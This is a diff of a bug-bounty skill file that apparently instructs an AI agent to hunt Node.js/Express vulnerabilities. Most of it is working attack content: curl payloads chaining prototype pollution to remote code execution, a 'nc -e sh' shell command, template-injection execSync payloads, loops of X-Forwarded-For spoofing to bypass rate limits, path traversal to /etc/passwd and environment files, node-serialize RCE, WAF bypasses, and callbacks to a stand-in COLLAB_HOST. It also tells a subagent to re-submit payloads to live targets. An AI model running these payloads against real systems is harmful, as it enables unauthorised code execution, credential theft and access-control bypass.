@@ -135,221 +135,326 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-NODEJS — Node.js Specific Vulnerabilities
-
 ## Crown Jewel Targets
 
-Prototype Pollution reaching a sink in Node.js backend = Critical RCE.
+Node.js/Express vulnerabilities share one structural theme: **untrusted input is merged into, or read back from, objects whose prototype chain is global**, and template engines / process spawners read *inherited* options without own-property checks. The bug is rarely in Express itself — it is in a merge utility plus a reachable gadget.
 
 **Highest-value chains:**
-- **Prototype Pollution → RCE** — `__proto__` injection via `lodash.merge` / `Object.assign` → polluted prototype reaches `child_process.exec` or `vm.runInNewContext` sink
-- **Express trust proxy** — `app.set('trust proxy', true)` without validation → attacker sets `X-Forwarded-For` to bypass IP allowlists or rate limits
-- **EJS/Pug SSTI** — template engine receives user input → `{{= process.mainModule.require('child_process').execSync('id') }}`
-- **`child_process` injection** — user input interpolated into shell command string → OS command injection
-- **`require()` path traversal** — attacker-controlled module path → load arbitrary file as JS
+- **Server-side prototype pollution → RCE** — `POST JSON body` → deep-merge (`lodash.merge`, `defaultsDeep`, `merge.recursive`, `qs`) → `Object.prototype` polluted (CWE-1321) → gadget reads inherited option (EJS `outputFunctionName`, `child_process` `shell`/`argv0`/`NODE_OPTIONS`/`execArgv`, `lodash.template` `sourceURL`/`variable`, Handlebars AST, `app.get('json spaces')`) → RCE (Critical). Elastic/Kibana, Rocket.Chat, HackerOne, Shopify precedent.
+- **Template engine SSTI → RCE** — EJS `settings[view options][outputFunctionName]` (CVE-2022-29078, Critical 9.8), Pug block gadget, Handlebars AST gadget, Nunjucks, `lodash._template` options (CVE-2021-23337). Any route that renders with user-influenced options.
+- **`trust proxy` / `X-Forwarded-For` spoofing** — IP-gated admin, debug endpoints, rate-limit bypass, IP-based auth bypass (Snapchat H1 #382678).
+- **Client-side prototype pollution → DOM XSS** — `/?__proto__[polluted]=x` parsed by jQuery BBQ / `can-deparam` → gadget reads into a DOM sink → DOM XSS on a premium domain (HackerOne/Wistia H1 #986386).
+- **TypeORM PP → SQL injection** (CVE-2020-8158, H1 #869574, Critical 9.9) — pollute `where` and merge it into subsequent `find()` queries.
+
+**Asset types that pay most:**
+- Kibana/Elastic deployments (CVE-2019-7609, 2020-7012/7013, 2024-37287, 2025-25014)
+- Rocket.Chat, HackerOne, GitHub (Electron), Snapchat, Shopify properties
+- The **Node.js third-party modules** ecosystem program (dozens of package-level PP reports with CVEs)
+- Any app with `X-Powered-By: Express` and a JSON body endpoint that deep-merges
+- Any EJS/Handlebars/Pug/Nunjucks render path reachable with query/header influence
 
 ---
 
 ## Attack Surface Signals
 
 ```
-X-Powered-By: Express           Confirms Express.js
-Node.js in error messages        Runtime detected
-package.json exposed             Dependency list + versions
-/proc/self/environ accessible    Environment variable exfil
-Error stack traces with .js paths  Node.js confirmed
-__proto__ in JSON accepted        Prototype pollution candidate
+X-Powered-By: Express header
+Deep-merge/clone utilities: _.merge, _.mergeWith, _.defaultsDeep, _.set, $.extend(deep),
+  deepmerge, set-value, mixin-deep, dot-prop, object-path, hoek.merge, merge.recursive
+Permissive parsers building nested objects: qs, jquery-deparam, jQuery BBQ, can-deparam,
+  minimist, yargs-parser, query-string
+Template engines: _.template, Handlebars.compile, ejs.render, pug.compile, nunjucks.compile
+RCE sinks: child_process.spawn/fork/exec/execSync, eval, new Function, vm.runInNewContext
+app.set('trust proxy', true) + req.ip-based ACLs/rate-limits
+Static/send modules: send, serve-static, express.static, http-server
+Deserialization: node-serialize, serialize-javascript (eval(unserialize()) sinks)
+Ecosystem command concatenation: node-df, tree-kill, git-promise, pm2.install(), devcert, bunyan
 ```
+
+**Error / fingerprint signals:**
+```
+ejs.js / handlebars / pug names in stack traces
+settings[view options] accepted in query params
+req.ip / IP-allowlist changes when X-Forwarded-For is set
+Response body pretty-printed or status override after __proto__ pollution
+```
+
+**Behavioral signals:**
+- `POST {"__proto__":{"json spaces":10}}` then a JSON response is pretty-printed → pollution landed
+- `POST {"__proto__":{"status":555}}` then a request returns 555 → pollution confirmed
+- `/?__proto__[polluted]=vuln` and `({}).polluted === 'vuln'` in console → client-side PP
+- `/{{7*7}}/` vs `<%= 7*7 %>` behavior differs → template engine present
 
 ---
 
-## Phase 1 — Fingerprint
+## Step-by-Step Hunting Methodology
+
+### Phase 1 — Fingerprint Node.js/Express
 
 ```bash
-# Confirm Node.js/Express
-curl -sI https://$TARGET/ | grep -i "x-powered-by\|nodejs\|express"
-
-# Check for package.json / node_modules exposure
-curl -s "https://$TARGET/package.json"
-curl -s "https://$TARGET/package-lock.json"
-curl -s "https://$TARGET/node_modules/.package-lock.json"
-
-# Error-based version detection
-curl -s "https://$TARGET/nonexistent-path-xyz" | grep -i "node\|express\|cannot GET"
+curl -skI https://$TARGET/ | grep -iE "X-Powered-By|Server|ETag"
+# Leaked package.json / source maps / comments for versions
+curl -sk https://$TARGET/package.json
+curl -sk https://$TARGET/js/main.js.map   # source maps -> original TS source + deps
 ```
 
----
-
-## Phase 2 — Prototype Pollution Detection
+### Phase 2 — Server-side prototype pollution (non-destructive confirmation)
 
 ```bash
-# JSON body injection — test if __proto__ is accepted
-curl -s -X POST https://$TARGET/api/merge \
-  -H "Content-Type: application/json" \
-  -d '{"__proto__": {"polluted": "yes"}}'
+# json spaces oracle (Express): pollute, then reissue a JSON-returning request
+curl -sk -X POST https://$TARGET/api/update -H 'Content-Type: application/json' \
+  -d '{"__proto__":{"json spaces":10}}'
+curl -sk https://$TARGET/api/data     # if body is pretty-printed -> PP landed
 
-# Constructor prototype
-curl -s -X POST https://$TARGET/api/settings \
-  -H "Content-Type: application/json" \
-  -d '{"constructor": {"prototype": {"isAdmin": true}}}'
+# status override oracle
+curl -sk -X POST https://$TARGET/api/update -H 'Content-Type: application/json' \
+  -d '{"__proto__":{"status":555}}'
+curl -sk -o /dev/null -w "%{http_code}\n" https://$TARGET/api/data   # 555 = PP
 
-# URL query param injection (qs library)
-curl -s "https://$TARGET/api/search?__proto__[polluted]=yes&query=test"
-curl -s "https://$TARGET/api/data?constructor[prototype][admin]=1"
-
-# Confirm pollution: does a subsequent request reflect the polluted key?
-curl -s "https://$TARGET/api/me" | grep -i "polluted\|isAdmin\|admin"
+# lodash-family reflection: {"foo":"bar","__proto__":{"a":"inherited"}}
+# foo reflects, a does not (lodash skips keys already present) -> PP confirmed
 ```
 
----
-
-## Phase 3 — Prototype Pollution → RCE Chain
+### Phase 3 — Prototype pollution → RCE escalation
 
 ```bash
-# If pollution is confirmed, attempt to reach dangerous sinks
+# EJS outputFunctionName (CVE-2022-29078) via query param
+curl -sk "https://$TARGET/page?id=2&settings[view options][outputFunctionName]=x;process.mainModule.require('child_process').execSync('nc -e sh 127.0.0.1 1337');s"
 
-# Sink 1: child_process via options.shell pollution
-curl -s -X POST https://$TARGET/api/update \
-  -H "Content-Type: application/json" \
-  -d '{
-    "__proto__": {
-      "shell": "node",
-      "NODE_OPTIONS": "--require /proc/self/fd/0",
-      "env": {"NODE_OPTIONS": "--inspect=COLLAB_HOST"}
-    }
-  }'
+# child_process spawn/fork options (PortSwigger chain) -> trigger any background job
+curl -sk -X POST https://$TARGET/api/update -H 'Content-Type: application/json' \
+  -d '{"__proto__":{"shell":"/proc/self/exe","argv0":"console.log(require(\"child_process\").execSync(\"id\").toString())","NODE_OPTIONS":"--require /proc/self/cmdline"}}'
 
-# Sink 2: lodash template pollution (CVE-2021-23337)
-curl -s -X POST https://$TARGET/api/render \
-  -H "Content-Type: application/json" \
-  -d '{"__proto__": {"sourceURL": "\nreturn process.mainModule.require(\"child_process\").execSync(\"id\").toString()//"}}'
+# Handlebars AST gadget (H1 #1043752)
+curl -sk -X POST https://$TARGET/api/update -H 'Content-Type: application/json' \
+  -d '{"__proto__":{"type":"Program","body":[{"type":"MustacheStatement","path":{"type":"PathExpression","parts":["constructor"],"data":false},"params":[{"type":"StringLiteral","value":"return process.mainModule.require(\"child_process\").execSync(\"id\").toString()"}],"hash":{"type":"Hash","pairs":[]}}]}}'
 
-# Sink 3: ejs template options pollution
-# If EJS is used for rendering, pollute the `opts.escapeXML` or `opts.outputFunctionName`
-curl -s -X POST https://$TARGET/api/template \
-  -H "Content-Type: application/json" \
-  -d '{"__proto__": {"outputFunctionName": "x;process.mainModule.require(\"child_process\").execSync(\"curl COLLAB_HOST/pp-rce\");x"}}'
-
-# OOB confirmation — check Interactsh for callback
+# Pug block gadget (uncatalogued)
+curl -sk -X POST https://$TARGET/api/update -H 'Content-Type: application/json' \
+  -d '{"__proto__":{"block":{"type":"Text","val":"x]);process.mainModule.require(\"child_process\").execSync(\"id\");//"}}}'
 ```
 
----
-
-## Phase 4 — Express Trust Proxy Abuse
+### Phase 4 — Template engine SSTI (EJS / Pug / Handlebars / lodash.template)
 
 ```bash
-# If Express has trust proxy enabled, X-Forwarded-For is trusted
-# Test: does spoofed IP bypass IP-based rate limiting or allowlist?
+# EJS: basic probe then RCE
+curl -sk "https://$TARGET/?id=<%= 7*7 %>"                      # 49 -> SSTI
+curl -sk "https://$TARGET/?id=<%= process.mainModule.require('child_process').execSync('id') %>"
 
-# Spoof IP to 127.0.0.1 (localhost bypass)
-curl -s -X POST https://$TARGET/api/admin/action \
-  -H "X-Forwarded-For: 127.0.0.1" \
-  -H "Content-Type: application/json" \
-  -d '{"action": "test"}'
-
-# Spoof to internal IP range
-curl -s -X POST https://$TARGET/api/internal \
-  -H "X-Forwarded-For: 10.0.0.1" \
-  -H "X-Real-IP: 10.0.0.1"
-
-# Rate limit bypass via rotating fake IPs
-for i in $(seq 1 50); do
-  curl -s https://$TARGET/api/login \
-    -H "X-Forwarded-For: 1.2.3.$i" \
-    -d '{"email":"admin@test.com","password":"wrong"}' \
-    -o /dev/null -w "$i: %{http_code}\n"
-done
+# lodash._template (CVE-2021-23337)
+curl -sk -X POST https://$TARGET/api/update -H 'Content-Type: application/json' \
+  -d '{"__proto__":{"variable":"x;process.mainModule.require(\"child_process\").execSync(\"id\");//"}}'
 ```
 
----
-
-## Phase 5 — Template Engine SSTI (EJS / Pug / Handlebars)
+### Phase 5 — `trust proxy` / X-Forwarded-For spoofing
 
 ```bash
-# EJS SSTI — if user input reaches EJS template context
-# Test basic: <%= 7*7 %> should return 49
-curl -s -X POST https://$TARGET/api/render \
-  -H "Content-Type: application/json" \
-  -d '{"template": "<%= 7*7 %>"}'
-
-# EJS RCE payload
-curl -s -X POST https://$TARGET/api/render \
-  -H "Content-Type: application/json" \
-  -d '{"template": "<%= process.mainModule.require(\"child_process\").execSync(\"id\").toString() %>"}'
-
-# Pug SSTI
-curl -s -X POST https://$TARGET/api/render \
-  -H "Content-Type: application/json" \
-  -d '{"template": "- var x = root.process\n= x.mainModule.require(\"child_process\").execSync(\"id\")"}'
-
-# Handlebars — prototype pollution via template
-curl -s -X POST https://$TARGET/api/render \
-  -H "Content-Type: application/json" \
-  -d '{"template": "{{#with \"s\" as |string|}}{{#with \"e\"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub \"constructor\")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push \"return process.mainModule.require(childprocess).execSync(id)\"}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}"}'
+curl -sk https://$TARGET/sensitive -H "X-Forwarded-For: 127.0.0.1" \
+  -H "X-Real-IP: 127.0.0.1" -H "X-Forwarded-Host: localhost"
+# Rotate fake IPs to bypass IP-based rate limits / allowlists
+for i in $(seq 1 100); do curl -sk -o /dev/null -H "X-Forwarded-For: 10.0.0.$i" https://$TARGET/login -X POST -d 'u=a&p=b'; done
 ```
 
----
-
-## Phase 6 — child_process Command Injection
+### Phase 6 — TypeORM PP → SQLi (CVE-2020-8158, H1 #869574)
 
 ```bash
-# Look for endpoints that run shell commands with user input
-# Signals: /api/convert, /api/exec, /api/ping, /api/scan
-
-# Basic injection test
-curl -s "https://$TARGET/api/ping?host=127.0.0.1;id"
-curl -s "https://$TARGET/api/convert?file=test.pdf;curl+COLLAB_HOST/ci"
-curl -s -X POST https://$TARGET/api/exec \
-  -H "Content-Type: application/json" \
-  -d '{"command": "ls", "args": ["&&", "curl", "COLLAB_HOST/ci"]}'
-
-# OOB via DNS
-curl -s "https://$TARGET/api/dns?host=\$(curl+COLLAB_HOST/dns-ci).example.com"
+curl -sk -X POST https://$TARGET/api/search -H 'Content-Type: application/json' \
+  -d '{"text":"a","title":{"__proto__":{"where":{"name":"sqlinjection","where":null}}}}'
+# any subsequent find() merges the injected WHERE into queries
 ```
 
----
-
-## Phase 7 — /proc/self/environ Exfil
+### Phase 7 — Path traversal in static/send modules
 
 ```bash
-# If LFI exists on Node.js app, /proc/self/environ leaks env vars
-curl -s "https://$TARGET/api/file?path=/proc/self/environ"
-curl -s "https://$TARGET/api/read?file=../../../../proc/self/environ"
+curl -sk "https://$TARGET/static/..%2f..%2f..%2fetc/passwd"
+curl -sk "https://$TARGET/static/%2e%2e%2f%2e%2e%2fetc%2fpasswd"
+curl -sk "https://$TARGET/static/....//....//etc/passwd"
+# /proc/self/environ exfil via XXE on legacy xml2js/libxml:
+#   <!DOCTYPE x [ <!ENTITY xxe SYSTEM "file:///proc/self/environ"> ]>
+```
 
-# Also check:
-curl -s "https://$TARGET/api/file?path=/proc/self/cmdline"  # full command line
-curl -s "https://$TARGET/api/file?path=/proc/self/cwd"       # working directory
+### Phase 8 — Deserialization / command-injection sinks
+
+```bash
+# node-serialize RCE (CVE-2017-5941)
+# require('node-serialize').unserialize('{"rce":"_$$ND_FUNC$$_function(){require(\"child_process\").execSync(\"id\",function(err,stdout){console.log(stdout)});}()"}')
+# ecosystem exec() sinks: pm2.install(name), node-df, tree-kill, git-promise, devcert
 ```
 
 ---
 
-## Chain Table
+## Payload & Detection Patterns
 
-| Node.js finding | Chain to | Impact |
-|----------------|----------|--------|
-| Prototype pollution confirmed | Find RCE sink (child_process, eval) | Critical RCE |
-| Express trust proxy | Bypass IP allowlist / rate limit | Auth bypass / DoS bypass |
-| SSTI in template engine | OS command execution | Critical RCE |
-| child_process injection | `id && curl COLLAB_HOST` | Critical RCE |
-| /proc/self/environ via LFI | AWS_ACCESS_KEY_ID leaked | Cloud compromise |
+**Server-side PP → RCE (EJS outputFunctionName) — CVE-2022-29078:**
+```json
+{"__proto__":{"outputFunctionName":"x=process.mainModule.require(\"child_process\").execSync(\"id\").toString();s"}}
+```
+Trigger via `?settings[view options][outputFunctionName]=...` or a JSON merge, then render any page.
+
+**Server-side PP → RCE (child_process options):**
+```json
+{"__proto__":{"shell":"/proc/self/exe","argv0":"console.log(require('child_process').execSync('id').toString())","NODE_OPTIONS":"--require /proc/self/cmdline"}}
+```
+
+**TypeORM PP → SQLi (CVE-2020-8158):**
+```json
+{"text":"a","title":{"__proto__":{"where":{"name":"sqlinjection","where":null}}}}
+```
+
+**node-serialize RCE (CVE-2017-5941):**
+```json
+{"rce":"_$$ND_FUNC$$_function(){require('child_process').execSync('id',function(err,stdout){console.log(stdout)});}()"}
+```
+
+**qs / Express DoS (CVE-2022-24999):**
+```
+GET /search?a[__proto__]=b&a[__proto__]&a[length]=100000000 HTTP/1.1
+```
+
+**Detection responses:**
+```
+# Confirmed PP:
+json-spaces or status overrides persist across requests, or the polluted key
+reflects/behaves differently from baseline (non-destructive oracles first).
+
+# Confirmed SSTI:
+7*7 probe returns 49 or template artifacts change; RCE payload returns command output.
+
+# Confirmed RCE via PP:
+command output (id) embedded in a rendered response, or OOB Collaborator/Interactsh callback.
+
+# Confirmed trust-proxy bypass:
+IP-gated resource becomes reachable, or rate-limit resets, after spoofing the header.
+
+# Confirmed client-side PP → DOM XSS:
+alert(1)/document.domain fires in a real browser (Burp DOM Invader or headed browser), not just
+a reflected string.
+```
+
+**Oracle rules:** 1) collect the baseline normal response first; 2) for PP use non-destructive oracles (json spaces, status, reflection) before any RCE attempt; 3) for RCE the oracle is command output or OOB callback; 4) two consecutive reproducible results = confirmed.
 
 ---
 
-## Validation
+## Common Root Causes
 
-- ✅ Prototype pollution: key appears in subsequent API responses without being sent
-- ✅ RCE chain: OOB callback received OR `id` output in response
-- ✅ Trust proxy: spoofed IP accepted, bypasses rate limit or allowlist
+1. **Unsafe recursive merge / clone** that copies `__proto__`/`constructor.prototype`/`prototype` keys (lodash pre-4.17.12, defaults-deep, merge.recursive, jQuery `$.extend` deep, TypeORM entity merge).
+2. **Option reads without `hasOwnProperty` guards** in template engines (EJS `outputFunctionName`, lodash `_.template` options) and process spawners (child_process, Kibana `patchOptions`) letting inherited polluted values become code/options.
+3. **Blind trust of forwarded headers** (`trust proxy` misconfiguration) for security decisions.
+4. **Command concatenation** in ecosystem packages (`exec`/`execFile` with string args).
+5. **Unsafe deserialization** (`unserialize()` with `_$$ND_FUNC$$_`).
+6. **Normalization bugs in static/send modules** and dynamic `require()`/`eval` on user input.
 
-**Severity:**
-- Prototype pollution → RCE: Critical
-- SSTI → RCE: Critical
-- child_process injection: Critical
-- Trust proxy → rate limit bypass: Medium
-- /proc/self/environ exfil: High (if cloud keys present)
-- CVSS 3.1: Critical (9.8 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H) — prototype pollution / SSTI / child_process RCE
-- CVSS 3.1: High (7.5 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N) — /proc/self/environ exfil
-- CVSS 3.1: Medium (5.3 AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:L/A:N) — trust proxy misconfiguration
+---
+
+## Bypass Techniques
+
+- **`__proto__` blocked?** — try `constructor.prototype.X`, `__proto__` in nested objects, JSON-duplicate keys, `{"__proto__":...}` vs `{"constructor":{"prototype":{...}}}`, and array-index forms (`a[__proto__]` via `qs`).
+- **WAF filtering `process.mainModule`?** — use `global.process`, `process.constructor.constructor('return process')().mainModule`, or `require('child_process')` via `require` from `process.binding('spawn_sync')`; split strings with concatenation.
+- **`child_process` import blocked?** — pollute `execArgv` with `--eval` or `NODE_OPTIONS=--require /proc/self/environ` plus an env-var payload for blind OOB.
+- **SSTI filter on `<%=`?** — EJS `-` variants, whitespace tricks, `%0a`, or move to the `outputFunctionName` PP path.
+- **trust-proxy rate-limit** — rotate `X-Forwarded-For`, `X-Real-IP`, `X-Client-IP`, `Forwarded`, `CF-Connecting-IP`, `True-Client-IP`.
+- **Encoded traversal blocked?** — double-encoding, `....//`, backslashes, Unicode overlong, `;` suffixes where the parser normalizes.
+
+---
+
+## Gate 0 Validation
+
+Before reporting, you must demonstrate ONE of these with a full request→response pair, reproduced more than once:
+
+1. **Actual code execution (RCE)** — `id`/`whoami` output in the response or a distinct verifiable state change via PP→RCE or SSTI — not merely a 500 or a prototype key that echoes.
+2. **Prototype pollution with a security consequence** — a non-destructive oracle (json spaces, status override, reflection delta) PLUS a demonstrable behavior change that matters (auth bypass, DoS, IP/ACL bypass), not just "a prototype key was set".
+3. **DOM XSS execution in a real browser** — client-side PP confirmed by `({}).polluted` AND a script execution (alert/document.domain) captured via headed browser or DOM Invader — a reflected string is NOT proof.
+4. **Authz/ACL bypass via header spoofing** — an IP-gated resource/rate-limit demonstrably changes behavior after spoofing the forwarded header.
+
+**NOT EXPLOITED (at most POTENTIAL):**
+- A polluted prototype key with no gadget reachable and no security consequence
+- "Package version suggests the CVE" without a live sink firing
+- SSTI template echo without execution
+- X-Forwarded-For that changes a log line but not a security decision
+
+Severity guide: PP→RCE (Critical 9.8); SSTI→RCE (Critical 9.8); TypeORM PP→SQLi (Critical 9.9 precedent); client-side PP→DOM XSS (Medium–High depending on host); trust-proxy bypass (High); ReDoS/DoS (Medium 7.5).
+
+---
+
+## Real Impact Examples
+
+**Scenario A — PP→RCE in Kibana (H1 #852613, #861744, CVE-2020-7012/7013).** Prototype pollution in Kibana's Upgrade Assistant and TSVB reached RCE on cloud-managed Elastic; both Critical. Lesson: PP in a management-adjacent app with any merge utility is an RCE chain, not a logic bug.
+
+**Scenario B — TypeORM PP→SQLi (H1 #869574, CVE-2020-8158, Critical 9.9).** A prototype pollution in TypeORM entity merging let an attacker inject a `where` clause into subsequent queries → SQL injection/DoS. Lesson: PP to SQLi is a real, separately-scored impact path.
+
+**Scenario C — Rocket.Chat admin RCE (H1 #1631258, CVE-2023-23917).** Server-side PP under an admin-privileged path led to RCE, Critical. Lesson: even restricted-context PP that lands on a spawn/template gadget is game over.
+
+**Scenario D — Client-side PP → DOM XSS on hackerone.com (H1 #986386).** A Wistia embed gadget parsed attacker-controlled `__proto__` from the URL into a DOM sink — reflected XSS on a premium host, Low severity but high profile. Lesson: third-party parser gadgets make premium domains reachable from a URL.
+
+**Scenario E — IP spoofing on Snapchat (H1 #382678).** `X-Forwarded-For: 127.0.0.1` bypassed IP-based access controls exposing bucket details; High. Lesson: any `trust proxy` app turns header spoofing into an authz bypass.
+
+**Scenario F — ReDoS via qs `__proto__` (CVE-2022-24999).** Overriding `Object.prototype` on parsed query forces deep object building → hang/crash on old Express. Lesson: PP also produces cheap DoS when RCE is not reachable.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 20+ verified public HackerOne Node.js/Express disclosures and 23 verified CVEs (confirmed against HackerOne page, NVD, GitHub Advisory, Snyk, or the ajaysenr archive). Coverage: **20 cited-by-ID + 23 CVEs + 0 fabricated**.
+
+**HackerOne reports:**
+- **#390847** — Node.js third-party modules: PP in cached-path-relative (CVE-2018-16472) — High 7.6.
+- **#380873** — Node.js third-party modules: lodash PP (CVE-2018-16487 family).
+- **#712065** — Node.js third-party modules: lodash PP (CVE-2020-8203 zipObjectDeep family).
+- **#380878** — Node.js third-party modules: defaults-deep PP.
+- **#381194** — Node.js third-party modules: merge.recursive PP.
+- **#454365** — Node.js third-party modules: jQuery `$.extend` PP (CVE-2019-11358).
+- **#869574** — Node.js third-party modules: TypeORM PP → SQLi/DoS — **Critical 9.9** (CVE-2020-8158).
+- **#1431042** — Node.js: PP via `console.table` (CVE-2022-21824).
+- **#1217956** — PP→RCE via EJS `outputFunctionName` (CVE-2022-29078 family).
+- **#1043752** — PP→RCE via Handlebars gadget.
+- **#904672** — Node.js third-party modules: SSTI in lodash.js.
+- **#878181** — child process environment injection via PP.
+- **#1631258** — Rocket.Chat: PP→RCE — Critical (CVE-2023-23917).
+- **#852613** — Elastic: Kibana 7.6.2 PP→RCE — Critical (CVE-2020-7012).
+- **#861744** — Elastic: Kibana 7.7.0 PP→RCE — Critical (CVE-2020-7013).
+- **#998398** — Elastic/Swiftype: PP→XSS.
+- **#986386** — HackerOne: reflected XSS via Wistia embed (client-side PP).
+- **#1271572** — HackerOne: server-side PP.
+- **#382678** — Snapchat: `X-Forwarded-For: 127.0.0.1` IP spoofing — High.
+- **#633364 / #630227** — Node.js third-party modules: `pm2.install()` command injection.
+- **#703412** — node-df RCE via insecure command concatenation.
+
+**CVEs:**
+- **PP:** CVE-2018-16472 (7.6), CVE-2018-16487 (High), CVE-2019-10744 (9.1), CVE-2020-8203 (7.4), CVE-2019-11358 (6.1), CVE-2020-8158 (9.9), CVE-2022-21824 (Low), CVE-2021-23383 (5.6), CVE-2026-33916 (2.1), CVE-2025-13465 (6.5), CVE-2026-55388 (8.1, piscina).
+- **SSTI/RCE:** CVE-2022-29078 (9.8), CVE-2021-23337 (7.2), CVE-2021-23369 (9.8), CVE-2021-21416 (Medium, XSS not RCE).
+- **Kibana:** CVE-2019-7609 (9.8), CVE-2020-7012 (8.8), CVE-2020-7013 (8.8), CVE-2024-37287 (8.9), CVE-2025-25014 (9.1), CVE-2024-12556 (8.7).
+- **Process/deserialization:** CVE-2017-5941 (9.8), CVE-2017-16042 (9.8), CVE-2023-23917 (8.8).
+- **ReDoS/DoS:** CVE-2022-24999 (7.5), CVE-2017-1000048 (5.0), CVE-2017-16138 (7.5).
+
+**Excluded (unverifiable / misattributed):**
+- **CVE-2020-7937 (Kibana)** — actual PP→RCE CVEs tied to the Kibana reports are 2020-7012/7013; 7937 not confirmed → excluded.
+- **CVE-2017-1000048 as a "Pug/Jade SSTI"** — it is a `qs` DoS; common misattribution. Pug PP-gadget RCE has no cataloged CVE → uncatalogued technique only.
+- **H1 #3122019** (fastify/view EJS) — program/title/severity not independently confirmed.
+- **H1 #1224089** — search snippet inconclusive.
+- **H1 #712065 → CVE mapping** — verified title, mapped to CVE-2020-8203 "family" only.
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (endpoint, merge utility, gadget chain, request→response pairs) to the subagent.
+2. The subagent must independently **re-submit the payload to the live target** and confirm code execution (command output), a reproducible pollution oracle, or an OOB callback — not restate the hypothesis.
+3. For client-side PP→DOM XSS, the subagent must run the payload in a real browser (DOM Invader or headed browser) and capture execution (alert/document.domain), not just a reflected string.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents "prototype key was set but no gadget fires", "template echo without execution", and "reflected string mistaken for DOM XSS" false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-prototype-pollution`** — full PP detection, gadget catalog, and `__proto__`/`constructor.prototype` bypass tables; this skill is the Node/Express-focused execution view.
+- **`hunt-ssti`** — EJS/Pug/Handlebars/Nunjucks engine fingerprinting and RCE escalation are shared technique.
+- **`hunt-sqli`** — TypeORM PP→SQLi (CVE-2020-8158) chains a PP primitive into the SQLi class.
+- **`hunt-nodejs`** — this skill; cross-reference with `hunt-source-leak` for package.json/source-map version disclosure that targets CVEs.
+- **`hunt-cache-poison` / `hunt-host-header`** — `trust proxy` header spoofing overlaps with cache-key and host-header injection chains.
+- **`security-arsenal`** — `ppmap`, `ppfuzz`, PPScan, Burp DOM Invader, `sstimap`, `commix`, `npm audit`/`osv-scanner`.
+- **`wstg`** — WSTG-INPV-02 (code injection), WSTG-INPV-07 (command injection), WSTG-INPV-08 (XSS incl. DOM), WSTG-SESS-* (header-trust) are the governing tests; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
